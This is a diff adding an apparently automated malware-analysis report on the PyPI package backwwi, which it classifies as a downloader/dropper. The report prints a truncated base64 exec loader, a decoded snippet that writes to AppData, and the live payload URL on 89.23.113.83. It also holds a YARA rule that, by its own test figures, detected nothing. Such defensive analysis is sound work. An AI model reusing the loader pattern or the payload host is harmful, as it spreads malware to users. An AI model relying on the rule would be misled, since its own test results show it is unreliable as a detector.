@@ -1,0 +1,158 @@
+{
+  "package": {
+    "name": "backwwi",
+    "version": "0.1.0",
+    "sha256": "5c616a58d252ced189bc041d0a892be4bbeaa41f6aae6f6bc079344985aafa8f",
+    "files_count": 35
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Gói tải và chạy một tệp tin từ URL cố định.",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "mypackagew/__init__.py",
+        "line": 145,
+        "snippet": "import requests import subprocess import threading import os path = os.environ[\"USERPROFILE\"] + \"\\AppData\\Local\\explorer.exe\" def process() -> None: i…"
+      },
+      "evidence_ids": [
+        "E24"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "http://89.23.113.83/calc.exe",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "",
+        "line": 0
+      }
+    },
+    {
+      "type": "ip",
+      "value": "89.23.113.83",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "",
+        "line": 0
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI backwwi==0.1.0 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1027",
+      "name": "Obfuscated Files or Information",
+      "evidence": "semgrep_scan: rule cmp198-decoded-exec-flow tại mypackagew/__init__.py:145",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "semgrep_scan: rule cmp198-decoded-exec-flow tại mypackagew/__init__.py:145",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_downloader_dropper\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"5c616a58d252ced189bc041d0a892be4bbeaa41f6aae6f6bc079344985aafa8f\"\n        package = \"backwwi==0.1.0\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $ioc0 = \"http://89.23.113.83/calc.exe\" ascii wide nocase\n        $ioc0_b64 = \"http://89.23.113.83/calc.exe\" base64\n        $ioc1 = \"89.23.113.83\" ascii wide nocase\n        $ioc1_b64 = \"89.23.113.83\" base64\n        $code0 = \"exec(f.read(), about)\" ascii\n        $code1 = \"self.decompressor = zlib.decompressobj()\" ascii\n        $code2 = \"os.system('{0} setup.py sdist bdist_wheel --universal'.format(sy\" ascii\n        $code3 = \">>> response = httpx.request('GET', 'https://httpbin.org/get')\" ascii\n        $api0 = \"base64.b64decode\" ascii\n        $api1 = \"b64decode(\" ascii\n        $api2 = \"zlib.decompress\" ascii\n        $api3 = \"exec(\" ascii\n        $api4 = \"os.system(\" ascii\n        $api5 = \"os.environ\" ascii\n    condition:\n        filesize < 2MB and ((any of ($ioc*) or 2 of ($code*)) and 1 of ($api*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 4,
+    "tool_calls": 5,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 14208,
+    "seconds": 202.11,
+    "ram_peak_mb": 435.1,
+    "ram_agent_peak_mb": 87.6,
+    "ram_source": "psutil",
+    "llm_ram_mb": 5217.1,
+    "llm_vram_mb": 0.0,
+    "iocs_duplicate": 1,
+    "attack_added": 3,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-decoded-exec-flow (other)",
+    "auto_decoded": 1,
+    "verify_targets": 3,
+    "verify": "scanner",
+    "check": {
+      "data": "import os; exec(base64.b64decode(b'aW1wb3J0IHJlcXVlc3RzCmltcG9ydCBzdWJwcm9jZXNzCmltcG9ydCB0aHJlYWRpbmcKaW1wb3J0IG9zCnBhdGggPSBvcy5lbnZpcm9uWyJVU0VSUFJPRklMRSJdICsgIlxBcHBEYXRhXExvY2FsXGV4cGxvcmVyLmV4Z",
+      "destination": "['http://89.23.113.83/calc.exe']",
+      "fits_purpose": "False"
+    },
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "ma_giau"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 28,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 8,
+      "family_filter": "downloader_dropper",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 332
+    },
+    "package_subdir": "tmp/tmpaidtw8z3/backwwi/backwwi-0.1.0"
+  },
+  "log_file": "eval/results/20261230_024249_moi-200/logs/20261230_040046_542295_2024-11-12-backwwi-v0.1.0.jsonl"
+}
